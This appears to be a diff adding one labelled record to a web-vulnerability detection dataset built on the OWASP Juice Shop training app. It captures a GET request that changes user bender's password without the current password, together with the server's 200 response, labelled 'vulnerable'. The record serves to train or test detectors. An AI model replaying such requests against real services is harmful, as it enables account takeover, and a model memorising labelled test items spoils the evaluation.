@@ -1,0 +1,122 @@
+{
+  "id": "R2-RESET-01",
+  "family": "password_reset",
+  "label": "vulnerable",
+  "reference": "https://github.com/juice-shop/juice-shop/blob/master/data/static/challenges.yml",
+  "description": "changePasswordBenderChallenge: đổi mật khẩu bender bằng GET chỉ có new và repeat, không có trường mật khẩu hiện tại, 200 trả bản ghi user.",
+  "transaction": {
+    "request": {
+      "method": "GET",
+      "url": "http://127.0.0.1:3000/rest/user/change-password?new=0SECRET0SECR&repeat=0SECRET0SECR",
+      "headers": {
+        "Host": "127.0.0.1:3000",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+        "Accept-Encoding": "identity",
+        "Accept": "application/json",
+        "Connection": "keep-alive",
+        "Authorization": "Bearer 0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDA"
+      },
+      "header_entries": [
+        {
+          "name": "Host",
+          "value": "127.0.0.1:3000"
+        },
+        {
+          "name": "User-Agent",
+          "value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36"
+        },
+        {
+          "name": "Accept-Encoding",
+          "value": "identity"
+        },
+        {
+          "name": "Accept",
+          "value": "application/json"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Authorization",
+          "value": "Bearer 0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDA"
+        }
+      ],
+      "body": null,
+      "parameters": {}
+    },
+    "response": {
+      "status_code": 200,
+      "headers": {
+        "Access-Control-Allow-Origin": "*",
+        "X-Content-Type-Options": "nosniff",
+        "X-Frame-Options": "SAMEORIGIN",
+        "Feature-Policy": "payment 'self'",
+        "X-Recruiting": "/#/jobs",
+        "Content-Type": "application/json; charset=utf-8",
+        "ETag": "W/\"157-xuIKa2AE5REBMmca/o8YC4MGwUw\"",
+        "Vary": "Accept-Encoding",
+        "Date": "Sun, 29 Nov 2026 17:42:22 GMT",
+        "Connection": "keep-alive",
+        "Keep-Alive": "timeout=5"
+      },
+      "header_entries": [
+        {
+          "name": "Access-Control-Allow-Origin",
+          "value": "*"
+        },
+        {
+          "name": "X-Content-Type-Options",
+          "value": "nosniff"
+        },
+        {
+          "name": "X-Frame-Options",
+          "value": "SAMEORIGIN"
+        },
+        {
+          "name": "Feature-Policy",
+          "value": "payment 'self'"
+        },
+        {
+          "name": "X-Recruiting",
+          "value": "/#/jobs"
+        },
+        {
+          "name": "Content-Type",
+          "value": "application/json; charset=utf-8"
+        },
+        {
+          "name": "ETag",
+          "value": "W/\"157-xuIKa2AE5REBMmca/o8YC4MGwUw\""
+        },
+        {
+          "name": "Vary",
+          "value": "Accept-Encoding"
+        },
+        {
+          "name": "Date",
+          "value": "Sun, 29 Nov 2026 17:42:22 GMT"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Keep-Alive",
+          "value": "timeout=5"
+        }
+      ],
+      "body": "{\"user\":{\"id\":3,\"username\":\"\",\"email\":\"bender@juice-sh.op\",\"password\":\"0REDACTED0REDACTED0REDACTED0REDA\",\"role\":\"customer\",\"deluxeToken\":\"\",\"lastLoginIp\":\"\",\"profileImage\":\"assets/public/images/uploads/default.svg\",\"totpSecret\":\"\",\"isActive\":true,\"createdAt\":\"2026-11-29T17:42:12.903Z\",\"updatedAt\":\"2026-11-29T17:42:22.717Z\",\"deletedAt\":null}}",
+      "response_time_ms": null,
+      "time_to_first_byte_ms": null,
+      "request_sent_at": null,
+      "response_time_source": null
+    }
+  },
+  "expected": [
+    "Password change without current password"
+  ],
+  "dataset": "juice_shop",
+  "captured_at": "2026-11-30T00:42:22.726876+07:00",
+  "collected_by": "Đặng Đức Tài (thu bằng Claude Code)"
+}
